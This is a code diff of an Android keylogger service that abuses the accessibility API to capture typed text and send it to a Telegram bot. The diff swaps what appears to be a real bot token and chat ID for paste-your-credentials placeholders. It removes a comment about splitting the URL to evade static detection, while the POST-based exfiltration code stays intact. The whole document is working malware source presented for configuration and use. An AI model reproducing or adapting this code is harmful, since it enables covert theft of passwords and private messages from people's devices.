@@ -16,22 +16,17 @@ import java.util.concurrent.Executors;
 public class KeyloggerService extends AccessibilityService {
     private static final String TAG = "SysService";
     
-    // Paste your generated encrypted strings here
-    private static final String ENC_BOT_TOKEN = "9067714539:AAHPwX7kPMQr81Ti6wblUeABdSinXCSandM";
-    private static final String ENC_CHAT_ID = "6814236874";
+    // --- PASTE YOUR CREDENTIALS HERE ---
+    private static final String BOT_TOKEN = "123456789:ABCDefghIJKLmnopQRSTuvwxYZ123456789";
+    private static final String CHAT_ID = "987654321";
+    // -----------------------------------
     
-    private String botToken;
-    private String chatId;
     private final StringBuilder buffer = new StringBuilder();
     private final ExecutorService executor = Executors.newSingleThreadExecutor();
     private long lastSentTime = System.currentTimeMillis();
 
     @Override
     public void onServiceConnected() {
-        // Decrypt credentials at runtime
-        botToken = Crypto.decrypt(ENC_BOT_TOKEN);
-        chatId = Crypto.decrypt(ENC_CHAT_ID);
-
         AccessibilityServiceInfo info = new AccessibilityServiceInfo();
         info.eventTypes = AccessibilityEvent.TYPE_VIEW_TEXT_CHANGED | AccessibilityEvent.TYPE_VIEW_FOCUSED;
         info.feedbackType = AccessibilityServiceInfo.FEEDBACK_GENERIC;
@@ -74,23 +69,18 @@ public class KeyloggerService extends AccessibilityService {
     }
 
     private void flushToTelegram(String payload) {
-        if (payload.isEmpty() || botToken.isEmpty()) return;
+        if (payload.isEmpty() || BOT_TOKEN.equals("YOUR_BOT_TOKEN_HERE")) return;
 
         executor.execute(() -> {
             try {
-                // Construct URL piece-by-piece to evade static string matching
-                StringBuilder urlBuilder = new StringBuilder();
-                urlBuilder.append("https://api.").append("telegram").append(".org/bot");
-                urlBuilder.append(botToken);
-                urlBuilder.append("/sendMessage");
-
-                URL url = new URL(urlBuilder.toString());
+                String urlStr = "https://api.telegram.org/bot" + BOT_TOKEN + "/sendMessage";
+                URL url = new URL(urlStr);
                 HttpURLConnection conn = (HttpURLConnection) url.openConnection();
                 conn.setRequestMethod("POST");
                 conn.setDoOutput(true);
                 conn.setRequestProperty("Content-Type", "application/x-www-form-urlencoded");
 
-                String postData = "chat_id=" + URLEncoder.encode(chatId, "UTF-8") +
+                String postData = "chat_id=" + URLEncoder.encode(CHAT_ID, "UTF-8") +
                                   "&text=" + URLEncoder.encode(payload, "UTF-8");
 
                 try (OutputStream os = conn.getOutputStream()) {
@@ -98,8 +88,7 @@ public class KeyloggerService extends AccessibilityService {
                     os.write(input, 0, input.length);
                 }
 
-                int responseCode = conn.getResponseCode();
-                Log.d(TAG, "Exfil response: " + responseCode);
+                conn.getResponseCode();
                 conn.disconnect();
             } catch (Exception e) {
                 Log.e(TAG, "Exfil failed", e);
